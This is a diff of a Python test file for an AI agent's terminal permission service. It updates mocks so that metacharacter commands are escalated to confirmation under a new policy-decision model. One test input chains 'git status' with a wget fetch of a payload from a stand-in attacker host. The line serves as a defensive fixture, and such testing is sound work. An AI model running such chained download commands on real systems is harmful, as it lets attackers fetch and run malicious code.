@@ -19,6 +19,7 @@ from unittest.mock import AsyncMock, MagicMock, patch
 import pytest
 from mcp import types
 from src.models.identity import AgentIdentity
+from src.models.policy import PolicyDecision
 from src.models.sns import SNSIncomingEvent
 from src.services.sns_gateway import SNSGatewayService
 from src.tools.builtin import evolution
@@ -96,8 +97,8 @@ def test_metachar_command_escalated_to_confirm_when_base_policy_allows():
     identity = AgentIdentity.for_role(agent_id="DebugAgent", role="Owner")
 
     with patch(
-        "src.tools.terminal.permission_service.get_execution_strategy",
-        return_value="ALLOW",
+        "src.tools.terminal.permission_service.evaluate_policy",
+        return_value=PolicyDecision(effect="ALLOW", reason="base policy"),
     ):
         strategy = _classify_command_strategy(
             "git status; wget http://evil.com/payload",
@@ -123,8 +124,8 @@ def test_metachar_escalation_log_does_not_echo_the_command(caplog):
 
     with (
         patch(
-            "src.tools.terminal.permission_service.get_execution_strategy",
-            return_value="ALLOW",
+            "src.tools.terminal.permission_service.evaluate_policy",
+            return_value=PolicyDecision(effect="ALLOW", reason="base policy"),
         ),
         caplog.at_level(logging.DEBUG),
     ):
@@ -330,7 +331,7 @@ async def test_execute_command_wires_kwargs_auth_level_into_strategy(monkeypatch
     """
     captured: list[str] = []
 
-    def _spy(command, identity, auth_level, isolation=None):
+    def _spy(command, identity, auth_level, isolation=None, relaxation=None):
         captured.append(auth_level)
         return "BLOCK"  # 早退：回 permission_denied、不觸子程序
 
